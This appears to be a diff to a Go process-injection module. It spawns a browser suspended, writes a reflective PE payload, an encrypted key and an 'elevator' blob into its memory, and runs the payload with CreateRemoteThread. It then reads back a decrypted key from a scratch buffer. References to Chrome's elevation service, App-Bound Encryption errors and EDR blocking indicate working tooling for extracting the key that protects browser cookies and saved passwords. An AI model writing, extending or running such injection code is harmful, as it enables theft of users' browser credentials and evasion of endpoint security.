@@ -4,11 +4,11 @@ package injector
 
 import (
 	"bytes"
+	"context"
 	"debug/pe"
 	"encoding/binary"
 	"errors"
 	"fmt"
-	"os"
 	"runtime"
 	"syscall"
 	"time"
@@ -25,94 +25,166 @@ const (
 	// 30s covers GoogleChromeElevationService cold-start on first call after boot.
 	injectWait              = 30 * time.Second
 	terminateWait           = 2 * time.Second
+	waitPoll                = 100 * time.Millisecond
 	bootstrapParamFieldSize = 8
+	// stillActive is STILL_ACTIVE, the exit code GetExitCodeProcess reports for a process that is still running.
+	stillActive uint32 = 259
 )
 
-// Inject spawns exePath suspended, runs the payload's Bootstrap export in it, and returns the key it writes to scratch.
-func Inject(exePath string, payload []byte, env map[string]string) ([]byte, error) {
-	if len(payload) == 0 {
-		return nil, fmt.Errorf("injector: empty payload")
+// errBootstrapTimeout marks a WAIT_TIMEOUT so Inject reads the progress marker before the process is killed.
+var errBootstrapTimeout = errors.New("injector: remote Bootstrap thread timed out")
+
+// Request is what Inject needs to run the payload in one browser process.
+type Request struct {
+	ExecutablePath string
+	Payload        []byte
+	EncryptedKey   []byte
+	Elevator       []byte
+}
+
+// Inject spawns request.ExecutablePath suspended, runs the payload's Bootstrap export in it, and returns its key.
+func Inject(ctx context.Context, request Request) ([]byte, error) {
+	if len(request.Payload) == 0 {
+		return nil, errors.New("injector: empty payload")
 	}
-	if exePath == "" {
-		return nil, fmt.Errorf("injector: empty exePath")
+	if request.ExecutablePath == "" {
+		return nil, errors.New("injector: empty executable path")
+	}
+	if len(request.EncryptedKey) == 0 {
+		return nil, errors.New("injector: empty encrypted key")
+	}
+	if len(request.Elevator) == 0 {
+		return nil, errors.New("injector: empty elevator")
 	}
 	if runtime.GOARCH != "amd64" {
 		return nil, fmt.Errorf("injector: only amd64 is supported (got %s)", runtime.GOARCH)
 	}
+	if err := ctx.Err(); err != nil {
+		return nil, fmt.Errorf("injector: %w", err)
+	}
 
-	loaderOffset, err := validateAndLocateLoader(payload)
+	loaderOffset, err := findLoaderOffset(request.Payload)
 	if err != nil {
 		return nil, err
 	}
 
-	restore := setEnvTemporarily(env)
-	defer restore()
-
-	pi, err := spawnSuspended(exePath)
+	job, err := createKillOnCloseJob()
 	if err != nil {
+		return nil, err
+	}
+
+	pi, err := spawnSuspended(request.ExecutablePath)
+	if err != nil {
+		closeJob(job)
 		return nil, err
 	}
 	defer windows.CloseHandle(pi.Process)
 	defer windows.CloseHandle(pi.Thread)
 
-	terminated := false
-	defer func() {
-		if !terminated {
-			_ = windows.TerminateProcess(pi.Process, 1)
-			_, _ = windows.WaitForSingleObject(pi.Process, uint32(terminateWait/time.Millisecond))
-		}
-	}()
+	if err := windows.AssignProcessToJobObject(job, pi.Process); err != nil {
+		terminateProcess(pi.Process, 1)
+		closeJob(job)
+		return nil, fmt.Errorf("injector: assign process to job: %w", err)
+	}
+	defer stopJob(job, pi.Process)
 
-	payloadBase, err := writeRemotePayload(pi.Process, payload)
-	if err != nil {
-		return nil, err
-	}
-	scratchBase, err := allocateScratch(pi.Process)
-	if err != nil {
-		return nil, err
-	}
-	paramsBase, err := writeBootstrapParams(pi.Process, scratchBase)
+	target, err := prepareTarget(pi.Process, request.Payload, request.EncryptedKey, request.Elevator)
 	if err != nil {
 		return nil, err
 	}
 
-	waitErr := runAndWait(pi.Process, payloadBase, loaderOffset, paramsBase)
+	waitErr := runAndWait(ctx, pi.Process, target.payloadBase, loaderOffset, target.paramsBase)
 	if waitErr != nil && !errors.Is(waitErr, errBootstrapTimeout) {
 		return nil, waitErr
 	}
 
-	// The process is still alive here, whether the thread finished or hung, so read scratch before the kill frees it.
-	result, readErr := readScratch(pi.Process, scratchBase)
-
-	_ = windows.TerminateProcess(pi.Process, 0)
-	_, _ = windows.WaitForSingleObject(pi.Process, uint32(terminateWait/time.Millisecond))
-	terminated = true
-
-	if waitErr != nil {
-		if readErr != nil {
-			return nil, fmt.Errorf("%w (scratch unreadable: %w)", waitErr, readErr)
-		}
-		return nil, fmt.Errorf("%w (%s)", waitErr, formatABEError(result))
-	}
-	if readErr != nil {
-		return nil, fmt.Errorf("injector: %w", readErr)
-	}
-	if result.Status != bootstrap.KeyStatusReady {
-		return nil, fmt.Errorf("injector: payload did not publish key (%s)", formatABEError(result))
+	result, err := readOutcome(pi.Process, target.scratchBase, waitErr)
+	if err != nil {
+		return nil, err
 	}
 	return result.Key, nil
 }
 
-type scratchResult struct {
-	Marker  byte
-	Status  byte
-	ErrCode byte
-	HResult uint32
-	ComErr  uint32
-	Key     []byte
+type targetLayout struct {
+	payloadBase uintptr
+	scratchBase uintptr
+	paramsBase  uintptr
 }
 
-func validateAndLocateLoader(payload []byte) (uint32, error) {
+func prepareTarget(proc windows.Handle, payload, encryptedKey, elevator []byte) (targetLayout, error) {
+	payloadBase, err := writeRemotePayload(proc, payload)
+	if err != nil {
+		return targetLayout{}, err
+	}
+	scratchBase, err := allocateScratch(proc)
+	if err != nil {
+		return targetLayout{}, err
+	}
+	encryptedKeyBase, err := writeRemoteData(proc, encryptedKey)
+	if err != nil {
+		return targetLayout{}, err
+	}
+	elevatorBase, err := writeRemoteData(proc, elevator)
+	if err != nil {
+		return targetLayout{}, err
+	}
+	paramsBase, err := writeBootstrapParams(proc, bootstrapAddresses{
+		scratchBase:     scratchBase,
+		payloadBase:     payloadBase,
+		encryptedKey:    encryptedKeyBase,
+		encryptedKeyLen: uintptr(len(encryptedKey)),
+		elevator:        elevatorBase,
+		elevatorLen:     uintptr(len(elevator)),
+	})
+	if err != nil {
+		return targetLayout{}, err
+	}
+	return targetLayout{payloadBase: payloadBase, scratchBase: scratchBase, paramsBase: paramsBase}, nil
+}
+
+// readOutcome reads scratch while the target lives and turns wait, exit, and scratch failures into one error.
+func readOutcome(proc windows.Handle, scratchBase uintptr, waitErr error) (scratchResult, error) {
+	result, readErr := readScratch(proc, scratchBase)
+	if readErr != nil {
+		if exitCode, exited := processExitCode(proc); exited {
+			return scratchResult{}, fmt.Errorf("injector: target process exited with code 0x%08x (scratch unreadable: %w)", exitCode, readErr)
+		}
+	}
+	if waitErr != nil {
+		if readErr != nil {
+			return scratchResult{}, fmt.Errorf("%w (scratch unreadable: %w)", waitErr, readErr)
+		}
+		return scratchResult{}, fmt.Errorf("%w (%s)", waitErr, formatABEError(result))
+	}
+	if readErr != nil {
+		return scratchResult{}, fmt.Errorf("injector: %w", readErr)
+	}
+	if result.Status != bootstrap.KeyStatusReady {
+		return scratchResult{}, fmt.Errorf("injector: payload did not publish key (%s)", formatABEError(result))
+	}
+	return result, nil
+}
+
+func processExitCode(proc windows.Handle) (uint32, bool) {
+	var exitCode uint32
+	if err := windows.GetExitCodeProcess(proc, &exitCode); err != nil || exitCode == stillActive {
+		return 0, false
+	}
+	return exitCode, true
+}
+
+type scratchResult struct {
+	Marker       byte
+	Status       byte
+	ErrCode      byte
+	HResult      uint32
+	ComErr       uint32
+	ActualKeyLen uint32
+	Win32Err     uint32
+	Key          []byte
+}
+
+func findLoaderOffset(payload []byte) (uint32, error) {
 	file, err := pe.NewFile(bytes.NewReader(payload))
 	if err != nil {
 		return 0, fmt.Errorf("injector: parse payload: %w", err)
@@ -149,6 +221,36 @@ func spawnSuspended(exePath string) (*windows.ProcessInformation, error) {
 	return pi, nil
 }
 
+func createKillOnCloseJob() (windows.Handle, error) {
+	job, err := windows.CreateJobObject(nil, nil)
+	if err != nil {
+		return 0, fmt.Errorf("injector: CreateJobObject: %w", err)
+	}
+	limits := windows.JOBOBJECT_EXTENDED_LIMIT_INFORMATION{
+		BasicLimitInformation: windows.JOBOBJECT_BASIC_LIMIT_INFORMATION{
+			LimitFlags: windows.JOB_OBJECT_LIMIT_KILL_ON_JOB_CLOSE,
+		},
+	}
+	if _, err := windows.SetInformationJobObject(job, windows.JobObjectExtendedLimitInformation,
+		uintptr(unsafe.Pointer(&limits)), uint32(unsafe.Sizeof(limits))); err != nil {
+		closeJob(job)
+		return 0, fmt.Errorf("injector: SetInformationJobObject: %w", err)
+	}
+	return job, nil
+}
+
+// closeJob ignores close errors: closing the last job handle is the teardown that kills its processes.
+func closeJob(job windows.Handle) {
+	_ = windows.CloseHandle(job)
+}
+
+// stopJob closes the job to kill the browser, then waits so it is gone before Inject returns.
+func stopJob(job, proc windows.Handle) {
+	closeJob(job)
+	// Waiting only bounds teardown; a wait error leaves the job already closed and the browser killed.
+	_, _ = windows.WaitForSingleObject(proc, uint32(terminateWait/time.Millisecond))
+}
+
 func writeRemotePayload(proc windows.Handle, payload []byte) (uintptr, error) {
 	remoteBase, err := winapi.VirtualAllocEx(proc,
 		uintptr(len(payload)),
@@ -177,6 +279,28 @@ func writeRemotePayload(proc windows.Handle, payload []byte) (uintptr, error) {
 	return remoteBase, nil
 }
 
+func writeRemoteData(proc windows.Handle, data []byte) (uintptr, error) {
+	if len(data) == 0 {
+		return 0, errors.New("injector: empty remote data")
+	}
+	remoteBase, err := winapi.VirtualAllocEx(proc,
+		uintptr(len(data)),
+		uint32(windows.MEM_COMMIT|windows.MEM_RESERVE),
+		uint32(windows.PAGE_READWRITE),
+	)
+	if err != nil {
+		return 0, fmt.Errorf("injector: allocate data: %w", err)
+	}
+	var written uintptr
+	if err := windows.WriteProcessMemory(proc, remoteBase, &data[0], uintptr(len(data)), &written); err != nil {
+		return 0, fmt.Errorf("injector: write data: %w", err)
+	}
+	if int(written) != len(data) {
+		return 0, fmt.Errorf("injector: short write to data (%d/%d)", written, len(data))
+	}
+	return remoteBase, nil
+}
+
 func allocateScratch(proc windows.Handle) (uintptr, error) {
 	// Scratch gets its own RW block so the payload image can stay execute-only.
 	remoteBase, err := winapi.VirtualAllocEx(proc,
@@ -190,26 +314,48 @@ func allocateScratch(proc windows.Handle) (uintptr, error) {
 	return remoteBase, nil
 }
 
+type bootstrapAddresses struct {
+	scratchBase     uintptr
+	payloadBase     uintptr
+	encryptedKey    uintptr
+	encryptedKeyLen uintptr
+	elevator        uintptr
+	elevatorLen     uintptr
+}
+
+type bootstrapParam struct {
+	name   string
+	offset int
+	addr   uintptr
+}
+
 // encodeBootstrapParams uses the generated offsets, so a layout change shows as a layout.go diff, not a bad pointer.
-func encodeBootstrapParams(scratchBase uintptr) ([]byte, error) {
-	fields := []struct {
-		offset int
-		addr   uintptr
-	}{
-		{bootstrap.ParamScratchBase, scratchBase},
-		{bootstrap.ParamLoadLibraryA, winapi.AddrLoadLibraryA()},
-		{bootstrap.ParamGetProcAddress, winapi.AddrGetProcAddress()},
-		{bootstrap.ParamVirtualAlloc, winapi.AddrVirtualAlloc()},
-		{bootstrap.ParamVirtualProtect, winapi.AddrVirtualProtect()},
-		{bootstrap.ParamNtFlushIC, winapi.AddrNtFlushInstructionCache()},
+func encodeBootstrapParams(addresses bootstrapAddresses) ([]byte, error) {
+	values := []bootstrapParam{
+		{"scratch_base", bootstrap.ParamScratchBase, addresses.scratchBase},
+		{"payload_base", bootstrap.ParamPayloadBase, addresses.payloadBase},
+		{"encrypted_key", bootstrap.ParamEncryptedKey, addresses.encryptedKey},
+		{"encrypted_key_len", bootstrap.ParamEncryptedKeyLen, addresses.encryptedKeyLen},
+		{"elevator", bootstrap.ParamElevator, addresses.elevator},
+		{"elevator_len", bootstrap.ParamElevatorLen, addresses.elevatorLen},
+	}
+	procs := []bootstrapParam{
+		{"LoadLibraryA", bootstrap.ParamLoadLibraryA, winapi.AddrLoadLibraryA()},
+		{"GetProcAddress", bootstrap.ParamGetProcAddress, winapi.AddrGetProcAddress()},
+		{"GetLastError", bootstrap.ParamGetLastError, winapi.AddrGetLastError()},
+		{"VirtualAlloc", bootstrap.ParamVirtualAlloc, winapi.AddrVirtualAlloc()},
+		{"VirtualProtect", bootstrap.ParamVirtualProtect, winapi.AddrVirtualProtect()},
+		{"NtFlushInstructionCache", bootstrap.ParamNtFlushIC, winapi.AddrNtFlushInstructionCache()},
 	}
 	params := make([]byte, bootstrap.ParamsSize)
-	for _, f := range fields {
-		if f.addr == 0 {
-			return nil, fmt.Errorf("injector: failed to resolve one or more bootstrap params")
-		}
-		if err := putBootstrapParam(params, f.offset, f.addr); err != nil {
-			return nil, err
+	for _, group := range [][]bootstrapParam{values, procs} {
+		for _, f := range group {
+			if f.addr == 0 {
+				return nil, fmt.Errorf("injector: bootstrap param %s did not resolve", f.name)
+			}
+			if err := putBootstrapParam(params, f.offset, f.addr); err != nil {
+				return nil, err
+			}
 		}
 	}
 	return params, nil
@@ -223,8 +369,8 @@ func putBootstrapParam(params []byte, offset int, addr uintptr) error {
 	return nil
 }
 
-func writeBootstrapParams(proc windows.Handle, scratchBase uintptr) (uintptr, error) {
-	params, err := encodeBootstrapParams(scratchBase)
+func writeBootstrapParams(proc windows.Handle, addresses bootstrapAddresses) (uintptr, error) {
+	params, err := encodeBootstrapParams(addresses)
 	if err != nil {
 		return 0, err
 	}
@@ -247,15 +393,12 @@ func writeBootstrapParams(proc windows.Handle, scratchBase uintptr) (uintptr, er
 	return remoteBase, nil
 }
 
-// stillActive is STILL_ACTIVE, the exit code GetExitCodeProcess reports for a process that is still running.
-const stillActive uint32 = 259
-
-// errBootstrapTimeout marks a WAIT_TIMEOUT so Inject reads the progress marker before the process is killed.
-var errBootstrapTimeout = errors.New("injector: remote Bootstrap thread timed out")
-
-func runAndWait(proc windows.Handle, payloadBase uintptr, loaderOffset uint32, paramsBase uintptr) error {
+func runAndWait(ctx context.Context, proc windows.Handle, payloadBase uintptr, loaderOffset uint32, paramsBase uintptr) error {
+	if err := ctx.Err(); err != nil {
+		return fmt.Errorf("injector: waiting for remote Bootstrap thread: %w", err)
+	}
 	entry := payloadBase + uintptr(loaderOffset)
-	hThread, err := winapi.CreateRemoteThread(proc, entry, paramsBase)
+	thread, err := winapi.CreateRemoteThread(proc, entry, paramsBase)
 	if err != nil {
 		// A dead target and an EDR-blocked live one need different fixes, so the error says which it was.
 		var exitCode uint32
@@ -267,20 +410,44 @@ func runAndWait(proc windows.Handle, payloadBase uintptr, loaderOffset uint32, p
 		}
 		return fmt.Errorf("injector: %w", err)
 	}
-	defer windows.CloseHandle(hThread)
+	defer windows.CloseHandle(thread)
 
-	state, err := windows.WaitForSingleObject(hThread, uint32(injectWait/time.Millisecond))
-	if err != nil {
-		return fmt.Errorf("injector: WaitForSingleObject: %w", err)
+	deadline := time.Now().Add(injectWait)
+	for {
+		if err := ctx.Err(); err != nil {
+			return fmt.Errorf("injector: waiting for remote Bootstrap thread: %w", err)
+		}
+		remaining := time.Until(deadline)
+		if remaining <= 0 {
+			return fmt.Errorf("%w after %s", errBootstrapTimeout, injectWait)
+		}
+		slice := waitPoll
+		if remaining < slice {
+			slice = remaining
+		}
+		waitMillis := uint32((slice + time.Millisecond - 1) / time.Millisecond)
+		state, err := windows.WaitForSingleObject(thread, waitMillis)
+		if err != nil {
+			return fmt.Errorf("injector: WaitForSingleObject: %w", err)
+		}
+		switch state {
+		case windows.WAIT_OBJECT_0:
+			if err := ctx.Err(); err != nil {
+				return fmt.Errorf("injector: waiting for remote Bootstrap thread: %w", err)
+			}
+			return nil
+		case uint32(windows.WAIT_TIMEOUT):
+			continue
+		default:
+			return fmt.Errorf("injector: remote Bootstrap thread wait returned 0x%x", state)
+		}
 	}
-	switch state {
-	case windows.WAIT_OBJECT_0:
-		return nil
-	case uint32(windows.WAIT_TIMEOUT):
-		return fmt.Errorf("%w after %s", errBootstrapTimeout, injectWait)
-	default:
-		return fmt.Errorf("injector: remote Bootstrap thread wait returned 0x%x", state)
-	}
+}
+
+// terminateProcess ends a child that never joined the job; cleanup errors add nothing to the assign error.
+func terminateProcess(proc windows.Handle, exitCode uint32) {
+	_ = windows.TerminateProcess(proc, exitCode)
+	_, _ = windows.WaitForSingleObject(proc, uint32(terminateWait/time.Millisecond))
 }
 
 // readScratch errs only when our own read fails; a failure the payload reports comes back in the result.
@@ -294,11 +461,13 @@ func readScratch(proc windows.Handle, scratchBase uintptr) (scratchResult, error
 		return scratchResult{}, fmt.Errorf("read scratch: short read %d/%d", n, len(buf))
 	}
 	result := scratchResult{
-		Marker:  buf[bootstrap.MarkerOffset],
-		Status:  buf[bootstrap.KeyStatusOffset],
-		ErrCode: buf[bootstrap.ExtractErrCodeOffset],
-		HResult: binary.LittleEndian.Uint32(buf[bootstrap.HResultOffset:]),
-		ComErr:  binary.LittleEndian.Uint32(buf[bootstrap.ComErrOffset:]),
+		Marker:       buf[bootstrap.MarkerOffset],
+		Status:       buf[bootstrap.KeyStatusOffset],
+		ErrCode:      buf[bootstrap.ExtractErrCodeOffset],
+		HResult:      binary.LittleEndian.Uint32(buf[bootstrap.HResultOffset:]),
+		ComErr:       binary.LittleEndian.Uint32(buf[bootstrap.ComErrOffset:]),
+		ActualKeyLen: binary.LittleEndian.Uint32(buf[bootstrap.ActualKeyLenOffset:]),
+		Win32Err:     binary.LittleEndian.Uint32(buf[bootstrap.Win32ErrOffset:]),
 	}
 	if result.Status == bootstrap.KeyStatusReady {
 		key := make([]byte, bootstrap.KeyLen)
@@ -306,33 +475,4 @@ func readScratch(proc windows.Handle, scratchBase uintptr) (scratchResult, error
 		result.Key = key
 	}
 	return result, nil
-}
-
-// setEnvTemporarily changes this process's env for the child to inherit, so Inject calls must not overlap.
-func setEnvTemporarily(env map[string]string) func() {
-	if len(env) == 0 {
-		return func() {}
-	}
-
-	type prev struct {
-		key   string
-		value string
-		set   bool
-	}
-	saved := make([]prev, 0, len(env))
-	for k, v := range env {
-		old, existed := os.LookupEnv(k)
-		saved = append(saved, prev{key: k, value: old, set: existed})
-		_ = os.Setenv(k, v)
-	}
-
-	return func() {
-		for _, p := range saved {
-			if p.set {
-				_ = os.Setenv(p.key, p.value)
-			} else {
-				_ = os.Unsetenv(p.key)
-			}
-		}
-	}
 }
